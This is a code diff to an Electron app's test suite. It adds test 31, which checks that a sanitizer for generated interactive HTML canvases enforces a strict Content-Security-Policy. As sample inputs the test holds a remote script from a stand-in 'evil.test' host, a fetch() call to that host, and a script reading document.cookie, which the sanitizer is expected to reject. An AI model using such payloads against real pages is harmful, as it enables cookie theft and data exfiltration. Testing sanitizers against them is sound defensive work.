@@ -44,7 +44,8 @@ buildSync({
       "export { buildInlineArtifactPreview } from './src/main/store/artifactPreview';",
       "export { appendTurnTelemetry, loadTurnTelemetry, summarizeTelemetry } from './src/main/store/telemetryStore';",
       "export { buildLocalTextServerArgs, getBundledTextRuntimeState } from './src/main/models/offlineModels';",
-      "export { exportPersonalBackupBundle, parsePersonalBackupBundle, mergePersonalBackup } from './src/main/store/profileBackup';"
+      "export { exportPersonalBackupBundle, parsePersonalBackupBundle, mergePersonalBackup } from './src/main/store/profileBackup';",
+      "export { validateInteractiveCanvasHtml, executeInteractiveCanvasTool } from './src/main/agent/tools/interactiveCanvas';"
     ].join('\n'),
     resolveDir: root,
     loader: 'ts'
@@ -129,7 +130,9 @@ const {
   getBundledTextRuntimeState,
   exportPersonalBackupBundle,
   parsePersonalBackupBundle,
-  mergePersonalBackup
+  mergePersonalBackup,
+  validateInteractiveCanvasHtml,
+  executeInteractiveCanvasTool
 } = require(bundle);
 
 app.setPath('userData', path.join(scratch, 'userdata'));
@@ -1484,6 +1487,26 @@ print(f"SUM={sum(vals)},AVG={sum(vals)/len(vals)}")
   assert.equal(merged.summary.memories, 1);
   assert.ok(merged.summary.entityNodes >= 2);
   console.log('PASS 30. AES-256-GCM encrypted personal backup protects secrets, rejects wrong password, and merges cleanly across machines');
+
+  // 31. Paradigm Leap #1: Sandboxed Generative UI Interactive Canvas (CSP + zero-network sanitizer + inline preview)
+  assert.equal(validateInteractiveCanvasHtml('<script src="https://evil.test/x.js"></script>').safe, false);
+  assert.equal(validateInteractiveCanvasHtml('<script>fetch("https://evil.test")</script>').safe, false);
+  assert.equal(validateInteractiveCanvasHtml('<script>console.log(document.cookie)</script>').safe, false);
+  const canvasRes = await executeInteractiveCanvasTool(
+    {
+      title: '三套旅游预算试算器',
+      html: '<div class="card"><h3>旅游预算</h3><input id="days" type="range" min="1" max="10" value="5" /><span id="out">5000</span><script>document.getElementById("days").oninput=e=>{document.getElementById("out").textContent=e.target.value*1000}</script></div>'
+    },
+    scratch
+  );
+  assert.equal(canvasRes.ok, true, canvasRes.text);
+  assert.ok(canvasRes.filePath && canvasRes.filePath.endsWith('.petpilot-app.html'));
+  const canvasPreview = buildInlineArtifactPreview(canvasRes.filePath);
+  assert.equal(canvasPreview?.kind, 'interactive_html');
+  assert.equal(canvasPreview?.title, '三套旅游预算试算器');
+  assert.match(canvasPreview?.html || '', /Content-Security-Policy/);
+  assert.match(canvasPreview?.html || '', /default-src 'none'/);
+  console.log('PASS 31. Generative UI interactive canvas enforces strict CSP sandbox, blocks network/cookies, and renders inline');
 }
 
 app.whenReady().then(async () => {
